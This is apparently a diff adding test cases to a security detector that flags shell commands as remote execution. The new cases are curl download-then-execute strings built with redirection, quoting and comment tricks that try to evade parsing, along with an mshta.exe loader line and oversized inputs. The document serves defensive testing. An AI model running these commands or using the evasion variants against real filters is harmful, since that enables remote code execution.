@@ -449,6 +449,18 @@ _PAD = "a" * 600
         ("curl -o a [inert] ; >$(echo f) bash a", "remote_execution"),
         ("curl -o a [inert] ; A=1 >" + "f" * 300 + " ./a", "remote_execution"),
         ('curl -o a [inert] ; >"' + "f " * 150 + '" bash a', "remote_execution"),
+        # The whole prefix must parse: a simple redirect, then a bad one.
+        ("curl -o a [inert] ; >f >$(echo $(echo g)) ./a", "remote_execution"),
+        ("curl -o a [inert] ; >f >" + "g" * 300 + " bash a", "remote_execution"),
+        ("curl -o a [inert] ; if x; then >f >" + "g" * 300 + " ./a; fi", "remote_execution"),
+        ("curl -o a [inert] ; env >f >" + "g" * 300 + " ./a", "remote_execution"),
+        ('curl -o a [inert] ; >f X="' + "b " * 150 + '" bash a', "remote_execution"),
+        ('curl -o a [inert] ; >"$(echo "a b")" bash a', "remote_execution"),
+        # A quote inside a comment does not open a string.
+        (
+            'curl -o a [inert] ; # it"s\necho "x\n"http://x.example/t?q=1&A=1" ./a',
+            "remote_execution",
+        ),
         ("curl -o a \uff02http://x.example/?q=1&./a\uff02", "remote_execution"),
         # Loaders with an .exe suffix or many options before the URL.
         ("mshta.exe http://x.example/a.hta", "remote_execution"),
@@ -669,6 +681,8 @@ def test_fail_closed_keeps_ordinary_setup(body):
         "curl " + "; >" * 30000,
         "curl " + '; >"' * 25000,
         "curl " + "; a=1 >$(" * 10000,
+        "curl " + "; env >f a=1 " * 7000,
+        "curl " + "# x\n" * 25000 + '"http://x.example/?a=1&b=2"',
         "base64 " * 7000 + ". -d " * 7000 + "|",
     ],
 )
